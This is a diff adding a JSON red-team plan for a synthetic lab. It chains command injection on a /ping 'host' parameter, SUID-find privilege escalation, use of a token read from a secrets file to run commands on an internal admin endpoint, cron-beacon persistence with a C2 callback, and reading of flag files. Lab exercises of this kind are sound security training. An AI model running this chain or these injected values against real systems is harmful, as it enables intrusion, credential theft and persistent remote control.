@@ -1,0 +1,83 @@
+{
+  "schema": "kara.redteam-plan/v1",
+  "data_nature": "synthetic_lab",
+  "source": "kara-redteam-lab",
+  "plan_id": "lab-redteam-suid-find-20261224",
+  "targets": [
+    "http://127.0.0.1:18088"
+  ],
+  "c2": {
+    "bind_host": "0.0.0.0",
+    "callback_host": "host.docker.internal",
+    "port": 0
+  },
+  "initial_access": {
+    "kind": "http-command-injection",
+    "session_id": "app",
+    "session_role": "user",
+    "url": "http://127.0.0.1:18088/ping",
+    "method": "GET",
+    "param": "host",
+    "inject": "127.0.0.1; {command}"
+  },
+  "privilege_escalation": {
+    "kind": "suid-find",
+    "from_session": "app",
+    "to_session": "app-root",
+    "suid_bin": "/usr/bin/find"
+  },
+  "lateral_movement": {
+    "kind": "http-master-token",
+    "from_session": "app-root",
+    "secret_path": "/app/config/secrets.json",
+    "secret_key": "internal_token",
+    "to_session": "internal",
+    "to_role": "root",
+    "expected_host": "kara-internal",
+    "url": "http://kara-internal:9000/admin/exec",
+    "token_param": "token",
+    "command_param": "cmd"
+  },
+  "persistence": {
+    "kind": "cron-beacon",
+    "sessions": [
+      "app-root",
+      "internal"
+    ],
+    "restart_timeout_seconds": 75
+  },
+  "collection": [
+    {
+      "name": "root_id",
+      "session": "app-root",
+      "command": "id"
+    },
+    {
+      "name": "root_host",
+      "session": "app-root",
+      "command": "hostname"
+    },
+    {
+      "name": "root_flag",
+      "session": "app-root",
+      "command": "cat /root/flag"
+    },
+    {
+      "name": "internal_id",
+      "session": "internal",
+      "command": "id"
+    },
+    {
+      "name": "internal_host",
+      "session": "internal",
+      "command": "hostname"
+    },
+    {
+      "name": "internal_flag",
+      "session": "internal",
+      "command": "cat /srv/flag"
+    }
+  ],
+  "rollback": true,
+  "plan_sha256": "0272a160d6b7c7056e14ae4f576aefe79b69deb28b1adc58671acf42805f7c24"
+}
